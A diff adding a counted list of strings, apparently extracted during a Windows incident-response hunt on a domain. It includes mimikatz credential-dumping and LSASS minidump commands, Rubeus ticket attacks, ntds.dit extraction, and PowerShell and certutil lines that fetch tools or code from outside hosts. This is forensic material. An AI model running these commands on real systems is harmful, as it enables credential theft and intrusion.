@@ -1,0 +1,1200 @@
+    303 svc_settle
+    169 schtasks
+    109 bitsadmin
+     77 schtasks.exe
+     69 CN=adm.r.cruz
+     66 MIZAN\svc_settle
+     65 C:\Windows\System32\certutil.exe
+     53 certutil
+     52 adm.r.cruz
+     51 MizanVPNUser
+     46 ParameterBinding(Measure-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 106 Stepping 6 (DeviceID = "CPU0")"
+     46 mimikatz
+     32 schtasks /
+     31 comsvcs.dll
+     31     $envelope.Decode([Convert]::FromBase64String($EncryptedProtectedSettings))
+     30 C:\Temp\Rubeus.exe
+     29 certutil.exe
+     25 mizan\svc_settle
+     24 Dupn=adm.r.cruz@corp.mizanchai
+     23 Rubeus
+     23 		$onboardingScriptContent = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($handlerSettings['protectedSettings'][$script:OnboardingScriptParameterName]))
+     21 \svc_settle
+     20      Principal Name=adm.r.cruz@corp.mizanchain.com
+     19 Rubeus.exe
+     18 schtasks /cr
+     17 procdump
+     16 Win32_Process
+     15 ntdsutil.exe
+     15 			Invoke-WebRequest -Uri $updatedFileURI -Proxy $script:proxyUri -OutFile $localFileName -TimeoutSec $script:getUpdatedFilesTimeoutSec -UseBasicParsing # Get latest file
+     15 bitsadmin.exe
+     14 schtasks 
+     14 ParameterBinding(Measure-Object): name="InputObject"; value="\\ca01\root\cimv2:Win32_Processor.DeviceID="CPU0""
+     14         $signatureBytes = [System.Convert]::FromBase64String($signature)
+     14 	$remoteHashObj = (Invoke-WebRequest $remoteUrl -Proxy $script:proxyUri -Method Head -TimeoutSec $script:getUpdatedFilesSignTimeoutSec -UseBasicParsing).Headers['Content-MD5']
+     13      Principal Name=adm.r.cruz@mizanchain.com
+     13 FromBase64String
+     13         $certByteArr = [System.Convert]::FromBase64String($cert)
+     12 MiniDump
+     12                 $fragment = [System.Convert]::FromBase64String($b64Fragment)
+     11 velociraptor-client.agenticir.si
+     11 schtasks.exe.mui
+     11 RunDll32 comsvcs.dll,MiniDump
+     11 	Process: Certify.exe
+     11 \device\harddiskvolume3\windows\system32\certutil.exe
+     11 &{750FC349-7655-4656-AD31-378A10AC9911}
+     11 2.4359911Z
+     10 Win32_Processor
+     10 Treasury    Disk  Y:                
+     10 -r rclone:
+     10 mimikatz # 
+      9 schtasks /run /tn "bku
+      9 MiniDumpWriteDump failed
+      9 \mimikatz\
+      9 GetProcAddress(MiniDumpWriteDump) failed
+      9 DownloadString
+      9 \device\harddiskvolume3\temp\mk.exe
+      9 "C:\Windows\system32\certutil.exe" -getreg CA\AuditFilter
+      9 C:\Temp\mk.exe
+      8 \windows\ntds\ntds.dit
+      8 Win32_Process'
+      8 Temp\Rubeus.ex
+      8 schtasks /run /tn
+      8 schtasks.exe /create
+      8 rclone/
+      8 p00-8827fc76e0674fd99112b37dbf03dc95-06aa274dd48d5611-00
+      8 ntdsutil.exe.mui
+      8 mimikatz(commandline) # %s
+      8 mimikatz 2.2.0 x64 (oe.eo)
+      8 http://www.w3.org/TR/1999/REC-xpath-19991116
+      8 \Device\HarddiskVolume3\Temp\Rubeus.exe
+      8 /c schtasks /
+      8 .15\Treasury 
+      7         Rubeus.exe kerberoast [[/spn:"blah/blah"] | [/spns:C:\temp\spns.txt]] [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/nowrap]
+      7 Primary:CLEARTEXT
+      7 \ntds.dit
+      7 mimikatz.exe
+      7 ForceLogsInMiniDump
+      7 ExecQueryAsync: select __RELPATH, __RELPATH from Win32_Process
+      7 ERROR kuhl_m_sekurlsa_pth ; SetThreadToken (0x%08x)
+      7 ERROR kuhl_m_sekurlsa_pth ; OpenProcessToken (0x%08x)
+      7 ERROR kuhl_m_sekurlsa_pth ; Missing at least one argument : ntlm/rc4 OR aes128 OR aes256
+      7 ERROR kuhl_m_sekurlsa_pth ; DuplicateTokenEx (0x%08x)
+      7 ERROR kuhl_m_sekurlsa_pth ; CreateProcessWithLogonW (0x%08x)
+      7 ERROR kuhl_m_sekurlsa_pth ; Bas user or LUID
+      7 Dupn=adm.r.cruz
+      7 corp.mizanchain.comsvc_settleca01
+      7 CN=MizanVPNUser,CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=corp,DC=mizanchain,DC=com
+      7 Bootstrap-2026.12.06T23.10.02.4359911Z.log
+      7 \\10.10.1.15\Treasury
+      6 schtasks /create /sc minute /mo 1 /tn igfxtrays /tr
+      6 schtasks /c
+      6         Rubeus.exe asreproast /outfile:hashes.txt /format:hashcat [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/des]
+      6 rclone
+      6 procdump64.exe
+      6 ParameterBinding(Select-String): name="InputObject"; value="#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      6 ParameterBinding(Out-String): name="InputObject"; value="#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      6 ParameterBinding(Out-Default): name="InputObject"; value="#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      6 ParameterBinding(ForEach-Object): name="InputObject"; value="#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      6 ntdsutil
+      6 Invoke-WebRequest
+      6 http://www.w3.org/TR/1999/REC-xslt-19991116
+      6 f99112aa3f0
+      6 ERROR kuhl_m_sekurlsa_pth ; GetTokenInformation (0x%08x)
+      6 Dupn=adm.r.cruz@corp.mi
+      6 \Device\HarddiskVolume3\Windows\System32\certutil.exe
+      6 "C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26100.4-0\MpCmdRun.exe" GetDeviceTicket -AccessKey E7D99112-5E14-FDD9-3EFD-B02DFDA6739F 
+      6 \comsvcs.dll
+      6 	CommandLine=("ARTEX-ESC1-PKINIT-FROM-CA01 " + (Get-Date -Format o)) | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc1_ca.txt
+      6 CommandInvocation(Rubeus.exe): "Rubeus.exe"
+      6 certutil.exe.mui
+      6 CertificateTemplate:MizanVPNUser
+      6 auditpol /get /subcategory:"Certification Services" | Select-String "Cert"; "AuditFilter: " + ((certutil -getreg CA\AuditFilter | Select-String "AuditFilter") -join " "); "CertSvc: " + (Get-Service CertSvc).Status; "4886/4887 local 7d: " + (Get-WinEvent -FilterHashtable @{LogName="Security";Id=4886,4887;StartTime=(Get-Date).AddDays(-7)} -ErrorAction SilentlyContinue | Measure-Object).Count
+      6  adm.r.cruz @ CORP
+      6 : adm.r.cruz 
+      6 \#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+      6 #0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+      5 y:CLEARTEXT
+      5 Win32_ProcessTrace
+      5 ="Select * From Win32_Process"
+      5 sekurlsa::krbtgt
+      5 schtasks.exe /create /tn "
+      5 schtasks.exe /create /tn
+      5 schtasks /create /tn "%s_2" /t
+      5 schtasks /create /tn "
+      5 .run("certutil -encodehex "
+      5         Rubeus.exe kerberoast /outfile:hashes.txt [[/spn:"blah/blah"] | [/spns:C:\temp\spns.txt
+      5 Rubeus.
+      5 procdump\x6
+      5 <procdump.exe
+      5 <procdumpdll.dll
+      5 procdump\arm6
+      5 <procdump
+      5 ParameterBinding(New-Object): name="ArgumentList"; value="corp.mizanchain.com\svc_settle, System.Security.SecureString"
+      5 p00-66b5f4df0f4e4a818046539911fede40-06aa274dd48d5611-00
+      5 Njrat 0.7www.upload.eeschtasks /create /sc minute /mo 1 /tn Server /tr [Sc
+      5 .mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      5 MiniDumpWriteDump
+      5 mimikatz_x64.
+      5 mimikatz for Windows
+      5 'mimikatz
+      5 mimikatz 
+      5 /k bitsadmin /trans
+      5 .Get("Win32_Process")
+      5 foreach($f in 'Rubeus.exe','mk.exe'){ if(-not(Test-Path "C:\Temp\$f")){ try{ Invoke-WebRequest -UseBasicParsing ($u+$f) -OutFile "C:\Temp\$f" }catch{ "dlfail $f" } } }
+      5 ERROR kuhl_m_sekurlsa_sk_search_file ; SetFilePointerEx (0x%08x)
+      5 ERROR kuhl_m_sekurlsa_sk_search_file ; ReadFile (0x%08x)
+      5 ERROR kuhl_m_sekurlsa_sk_search_file ; GetFileSizeEx (0x%08x)
+      5 ERROR kuhl_m_sekurlsa_sk_search_file ; CreateFile (0x%08x)
+      5 ERROR kuhl_m_sekurlsa_sk_candidatekey_add ; No key?
+      5 ERROR kuhl_m_sekurlsa_kerberos_enum_tickets ; kull_m_file_writeData (0x%08x)
+      5 ERROR kuhl_m_sekurlsa_enum_kerberos_callback_pth ; kull_m_memory_copy (0x%08x)
+      5 distinguishedName = MizanVPNUser
+      5 \Device\HarddiskVolume3\WindowsAzure\Logs\Plugins\Microsoft.Azure.AzureDefenderForServers.MDE.Windows\1.0.21.0\Bootstrap-2026.12.06T23.10.02.4359911Z.log
+      5 \Device\HarddiskVolume3\Temp\mk.exe
+      5 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T18:11:29Z"}
+      5 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T16:42:56Z"}
+      5 C:\WINDOWS\system32\comsvcs.dll
+      5 c schtasks /create /tn "
+      5 /c schtasks /create /f /sc onlogon /ru system /rl highest /tn
+      5 /C schtasks /C
+      5 cn = MizanVPNUser
+      5 CLEARTEXT
+      5 chiselcl
+      5 \certutil.exe
+      5 \bitsadmin.exe
+      5 =adm.r.cruz
+      5 9911Z.lo
+      5 9911b3995b0
+      5 2ac9911497
+      5 1f4ec98d8c21483f879911
+      5 $$_systemapps_shared_audio_4104d1ba307aa0461763971d89be1806ad0f995a7a1f4ec98d8c21483f879911_06c93829e2ace723.cdf-ms
+      4 ze871c140-8e54-4904-91f8-2be79ab291a0}\' has GUID {e871c140-8e54-4904-91f8-2be79ab291a0}, size 136243523584, free 105319911424, drive letter 'C', label 'Windows', on 1 disks.
+      4 yukschtasks.z
+      4 \windows\ntds\ntds.dit /d
+      4 %windir%\system32\schtasks.exe
+      4 Win32_ProcessStopTrace
+      4 Win32_ProcessStartTrace
+      4 us_03ff99112aa3f07
+      4 :upn=adm.r.cruz
+      4 tox:3728e933284ce638d06fcf1cbe921096e102508bd370d6d23137d3271ee57338
+      4 timestamp.digicert.com/registeredcertutil.exe -f -Enterprise -addstore
+      4 tchisel
+      4 T<Bootstrap-2026.12.06T23.10.02.4359911
+      4 System.Management.ManagementObject#root\cimv2\Win32_ProcessXXX
+      4 \system32\schtasks.exe /Run /i /TN "
+      4 stem32\comsvcs.dll
+      4 Start IWbemServices::ExecMethod - ROOT\CIMV2 : Win32_Process::Create
+      4 Software\\Microsoft\\Windows\\CurrentVersion\\Run
+      4 software\microsoft\amsi\providersschtasks /create /tn "
+      4 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'
+      4 SELECT * FROM Win32_Process
+      4 Select CommandLine, ProcessID from Win32_Process
+      4 sekurlsa::tickets /export
+      4 sekurlsa::logonpasswords
+      4 schtasks /Run /TN
+      4 schtasks.execreate /sc /mo 1 /tntaskmgramdgeforceselect * from win32_displayconfiguration
+      4 \schtasks.exe /create /f /t
+      4 schtasks.ex
+      4 schtasks /delete /tn wm /f
+      4 schtasks /delete /tn "%s" /f
+      4 schtasks/D
+      4 schtasks /create /xml "dis_au.xml" /f
+      4 schtasks /create /tn "windowsupdate"
+      4 schtasks /create /tn update_upd
+      4 schtasks /Create /SC MINUTE /TN
+      4 schtasks /create /sc minute /mo 1 /tn SidebarUpdate /trSandboxieDcomLaunch
+      4 schtasks /create /sc minute /mo 1 /tn Desktop /trdel Del.bat
+      4 schtasks /create /f /tn "
+      4 schtasks /CRE
+      4 rUpdateChecker.ps1/c powershell -exec bypass -window hidden -nologo -commandschtasks /create /F /ru SYSTEM /sc minute /mo 1 /tn "\UpdateTasks\JavaUpdates" /tr "wscript /b \
+      4         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:
+      4 Rubeus/
+      4 rclone q 
+      4 {RC58-XM4I-K5DI-MW48-2CB8-O4QQ}ping -n 3 localhost & schtasks /create /tn \patch\ntd2.dll\patch\krn.dll
+      4 procdump\x8
+      4 procdump\x64\dbghelp.d
+      4 procdump\x64\dbghel
+      4 procdump <pid> <path> Create a process minidump.
+      4 <procdump.e
+      4 procdumpdll.dll
+      4 procdumpdll
+      4 procdumpdl
+      4 procdump\arm64
+      4 <procdump64.exeH
+      4 procdump64.ex
+      4 \procdump
+      4 powershell.exe -noprofile -executionpolicy bypass -encodedcommandschtasks /create /tn "crysomeloader" /tr
+      4 powershell -Command "Invoke-WebRequest -Urihttps://github.com/ricocajpg/farmac/raw/refs/heads/main/https://github.com/diperkla/deljack/raw/refs/heads/main/
+      4 ParameterBinding(Out-String): name="InputObject"; value="OK           Y:        \\10.10.1.15\Treasury     Microsoft Windows Network"
+      4 ParameterBinding(New-Object): name="ArgumentList"; value="svc_settle, <REDACTED-SMB-PASSWORD>, corp.mizanchain.com"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64"
+      4 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump"
+      4 <p>3728e933284ce638d06fcf1cbe921096e102508bd370d6d23137d3271ee57338</p>
+      4 osecweb.ir/js/c "powershell -command IEX(New-Object Net.Webclient).DownloadString('%s/%s')"/c ping 127.0.0.1 && del "%s" >> NULconfig_20.ps1config_40.ps1
+      4 ntds.dit" -s "system" -p
+      4 	\ntds.dit
+      4 name=hacktool:win32/mimikatz
+      4 .MiniDumpIOCallback
+      4 .MiniDumpCallbackInput
+      4 mimikatz_trunk.zip
+      4 mimikatz RPC
+      4   .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+      4 .   mimikatz 2.2.0 (x64) 
+      4 /mimikatz
+      4 mimikatz #
+      4 lprocdump/.cl
+      4 lone.org|rclone/1.55.1\gsl\filesync:--log-filetherapeutic guidelinesginesysfilestoragedellfiletransferutil.exeaegis\hbrclient\\games vr\armgddn browser\ag.exersymdrv.exe
+      4 log mimikatz input/output to file
+      4 InMiniDump
+      4  ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+      4 gentil kiwimimikatzopen the driver mimikatz : \\.\mimikatzunable to communicate with the driver mimikatz
+      4 f49adad4-576c-4c07-9911-90f4b9058d92
+      4 {f102501f-15
+      4 ERROR mimikatz_initOrClean ; CoInitializeEx: %08x
+      4 ERROR mimikatz_initOrClean ; Co
+      4 ERROR kuhl_m_sekurlsa_enum_ke
+      4 ERROR kuhl_m_sekurlsa_acquireLSA ; Lo
+      4 ERROR kuhl_m_sekurlsa_
+      4 ec98d8c21483f879911_06c
+      4 Dupn=adm.r.cruz@
+      4 downloads\tools\werregbackup.regqprotection sensedatamanagementgatewayschtasks.exe /delete\icloud\icloudmigrate.exelvfinstallserviceacerqaagentsvis
+      4 -d ntds.dit
+      4 \Device\LanmanRedirector\;Y:00000000000003e7\10.10.1.15\Treasury
+      4 DBE9911E-C97
+      4 \??\C:\Windows\system32\schtasks.exe
+      4 "C:\Windows\system32\net.exe" use Y: \\10.10.1.15\Treasury /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      4 @C:\Windows\system32\certutil.exe
+      4 /C schtasks.exe /Create /TN omg /TR
+      4 /c schtasks /create /tn "
+      4 /c schtasks /create /ru system /sc minute /mo
+      4 /c schtasks /create /f /sc onlogon /rl highest /tn
+      4 /C powershell -Command "Invoke-WebRequest -Uri/C powershell -Command "Add-MpPreference -ExclusionPath
+      4 	CommandLine=foreach($f in 'Rubeus.exe','mk.exe'){ if(-not(Test-Path "C:\Temp\$f")){ try{ Invoke-WebRequest -UseBasicParsing ($u+$f) -OutFile "C:\Temp\$f" }catch{ "dlfail $f" } } }
+      4 CommandInvocation(Invoke-WebRequest): "Invoke-WebRequest"
+      4 CN=MizanVPNUser
+      4 CLEARTEX
+      4 chisel-v
+      4 certutil.exe -urlcache -split -f "https://
+      4 certutil.ex
+      4 certutil -decode
+      4 certutil -ad
+      4 c9911d86ae4
+      4 &{C5AE8BEA-9911-4338-B027-B9549BDE12D8}
+      4 bitsadmin.exe.mui
+      4 \bitsadmin.ex
+      4 ("ARTEX-ESC1-PKINIT-FROM-CA01 " + (Get-
+      4 ("ARTEX-ESC1-PKINIT-FROM-CA01 " +
+      4 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.33822_none_0185e6a8db11a728\certutil.exe
+      4 amd64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.33822_none_0185e6a8db11a728\certenc.dll
+      4 =adm.r.cruz@mizanc
+      4 AA91E-9911-4ED8-9C15-
+      4 99118322039b83
+      4 99115627f4036a
+      4 95fdd4868cf6f992c23bfe9911e63fa6fef1257e8caf
+      4 79911_06c9382
+      4 59911Z.lo
+      4 2c23bfe9911e
+      4 2ac9911497cf50cc8224ebc03eaba
+      4 2AC9911497C
+      4 2ac991149
+      4 2.4359911Z.lo
+      4 2.4359911Z.l
+      4 \1\mimikatz\x32\mimilove.exe
+      4 \1\mimikatz\x32\mimikatz.exe
+      4 1it={5}&autofill={6}&wallets={7}&id={8}&version={9}whoiam.space/gate.phpscreen.jpegpurple\accounts.xmlExodus\exodus.walletrecentservers.xmlsitemanager.xmlselect * from Win32_VideoControllerselect * from Win32_Processorselect * from Win32_DiskDrive
+      4 \10.10.1.15\Treasury
+      4 0b32a910250
+      4 	$remoteHashObj = (Invoke-WebRequest $remoteUrl -Proxy $script:proxyUri -Method Head -TimeoutSec $script:getUpdatedFilesSignTimeoutSec -UseBasicPar
+      4 ($in){$out = [System.Convert]::FromBase64String($in);return [System.Text.Encoding]::UTF8.GetString($out);}
+      4  $cred = New-Object System.Net.NetworkCredential('svc_settle','<REDACTED-SMB-PASSWORD>','corp.mizanchain.com')
+      3 \;Y:00000000000003e7\10.10.1.15\Treasury
+      3 %windir%\system32\schtasks.exe /query /v /fo CSV
+      3 [{"version":"1","timestampUTC":"2026-12-06T23:11:22.4248847Z","status":{"name":"RunCommand_34","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"=== LDP_FQDN_SSL\nERR: Exception calling \"Bind\" with \"
+      3 :upn=adm.r.cruz@mizanchai
+      3 [!] Unhandled Rubeus exception:
+      3 tory\ntds.dit
+      3  * to 0 will take all 'cmd' and 'mimikatz' process
+      3 System.Management.ManagementObject#root\cimv2\Win32_Process
+      3 \System32\certutil.exe
+      3 \svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | O
+      3 svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | O
+      3 svc_settle '<REDACTED-SMB-PASSWORD>' 2>&
+      3 \svc_settle <REDACTED-SMB-PASSWORD>
+      3 svc_settle','<REDACTED-SMB-PASSWORD>')
+      3 \svc_settle 'o
+      3 svc_settleca0
+      3 Start IWbemServices::ExecNotificationQuery - ROOT\CIMV2 : SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'
+      3 shell.run("schtasks.exe /crea
+      3 SHELLEXECUTE ( "schtasks" , "
+      3 select * from Win32_ProcessStopTrace
+      3 select * from Win32_ProcessStartTrace
+      3 SELECT * FROM Win32_Processor
+      3 sekurlsa_msv_enum_cred_callback_pt
+      3 sekurlsa::logonpasswords exi
+      3 @sekurlsa::logonpasswords
+      3 sekurlsa::logon
+      3 sekurlsa::cre
+      3 sekurlsa
+      3 schtasks /run /tn 
+      3 schtasks /run /i /tn "win_kms_key" >
+      3 schtasks /Create /ST
+      3 schtasks /Create /SC MINUTE /M
+      3 schtasks /create
+      3  & schtasks /
+      3 "%s\certutil.exe" -urlcache -spl
+      3 .run "cmd /c bitsadmin /transfer /downl
+      3 Rubeus, Version=1.0.0.0, Culture=neutral, PublicKeyToken=null
+      3  Rubeus' 'golden'
+      3 Rubeus' 'go
+      3         Rubeus.exe kirbi /kirbi:<BASE64 | FILEPATH> /sessionkey:SESSIONKEY /sessionetype:DES|RC4|AES128|AES256 [/ptt] [/luid:X] [outfile:FILENAME] [/nowrap]
+      3 \Rubeus.exe
+      3 Rubeus.ex
+      3 Rubeus/1.0
+      3 rnss\certutil -A -t "TCu" -i "
+      3 Remove mimikatz driver (mimidrv)
+      3 Remote Win32_Process:Create
+      3 rclone.exe
+      3 rclone.e
+      3 Quit mimikatz
+      3 \procdump\x8
+      3 procdump.exe
+      3 procdump\arm64\dbgcore.d
+      3 <procdump64.exeX
+      3 [*] Printing argument list for use with Rubeus' 'golden' or 'silver' commands:
+      3 Plugin] Invokeschtasks.e
+      3 ParameterBinding(Invoke-WebRequest): name="UseBasicParsing"; value="True"
+      3 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll"
+      3 OK           Y:        \\10.10.1.15\Treasury     Microsoft Windows Network
+      3 \ntdsutil.exe nt
+      3 ntds.dit
+      3 -nomimikatz-pedokrem
+      3 ng(Measure-Object): name="InputObject"; value="\\ca01\root\cimv2:Win32_Processor.DeviceID="CPU0
+      3 + net use Z: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle ' ...
+      3 + net use \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle 'o3W ...
+      3 m\svc_settle'
+      3 <mk.exe
+      3 MiniDumpDir
+      3 mimikatz-x64.zi
+      3 mimikatz_x64_sysfiles_%u
+      3 mimikatz_x64
+      3 mimikatz(p
+      3 \mimikatz\netpass.exe
+      3 \mimikatz\netpass64.exe
+      3 mimikatz.log
+      3 mimikatz Ho, hey! I'm a DC :)
+      3 \mimikatz.exe
+      3 mimikatz driver (mimidrv)
+      3 mimikatz_dpapi_cache.ndr
+      3 mimikatz_do
+      3 mimikatz(co
+      3 mimikatz 2.2.0 (x64) #1904
+      3 mimikatz 2.2.0 (arch x64)
+      3  mimikatz 
+      3 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_ProcessXXX
+      3 Microsoft.Management.Infrastructure.CimInstance#root/cimv2/Win32_Process
+      3 Log mimikatz input/output to file
+      3 Local Win32_Process:Create
+      3 Line=("ARTEX-ESC1-PKINIT-FROM-CA01 " +
+      3 lect __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      3     [IO.File]::WriteAllBytes("ticket.kirbi", [Convert]::FromBase64String("aa..."))
+      3 Install and/or start mimikatz driver (mimidrv)
+      3 hub.com/schtasks 
+      3 ='hBjnKTqfXoEiIHyUmSwQbFutPveORzdYJAcsaxpDWVGLCrNMglZk';$=[System.Convert]::FromBase64String([S
+      3 fd99112b37dbf03dc9
+      3 ezb92/mimikatz-2
+      3 ExecQueryAsync: select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      3 ERROR mimikatz_doLocal ; "%s" module not found !
+      3 ERROR mimikatz_doLocal ; "%s" command of "%s" module not found !
+      3 ERROR kuhl_m_sekurlsa_sk_tryDecode ; SkpEncryptionWorker(decrypt): 0x%08x -- invalidating the ke
+      3 er2/c schtasks /del
+      3 e0674fd99112b37dbf03dc
+      3 ).DownloadString(-nop 
+      3 DOCTreasury_Committee_Mi
+      3 \Device\HarddiskVolume3\Windows\System32\en-US\certutil.exe.mui
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\procdump.exe
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbghelp.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64
+      3 \Device\HarddiskVolume3\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      3 )d2lubWdtdHM6e2ltcGVyc29uYXRpb25MZXZlbD1pbXBlcnNvbmF0ZX0hXFwSelect * from Win32_ProcessorArchiwum
+      3 "C:\Windows\system32\net.exe" use Z: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      3 "C:\Windows\system32\net.exe" use \\dc01.corp.mizanchain.com\SYSVOL /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      3 "C:\Windows\system32\net.exe" use \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      3 "C:\Windows\system32\certutil.exe" -setreg CA\AuditFilter 127
+      3 C:\Windows\PSEXESVC.exe
+      3 "C:\Temp\Rubeus.exe" ptt /ticket:C:\Temp\adm.kirbi
